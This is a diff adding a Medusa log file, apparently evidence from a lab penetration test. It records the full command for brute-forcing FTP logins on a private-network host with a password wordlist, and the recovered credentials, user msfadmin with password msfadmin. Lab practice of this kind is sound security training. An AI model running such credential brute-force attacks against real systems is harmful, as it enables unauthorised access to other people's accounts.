@@ -1,0 +1,4 @@
+# Medusa v.2.3 (2026-11-27 12:39:09)
+# medusa -h 192.168.3.65 -u msfadmin -P wordlists/ftp-senha.txt -M ftp -t 1 -f -O evidencias/02-ftp/medusa-ftp.txt 
+2026-11-27 12:39:19 ACCOUNT FOUND: [ftp] Host: 192.168.3.65 User: msfadmin Password: msfadmin [SUCCESS]
+# Medusa has finished (2026-11-27 12:39:19).
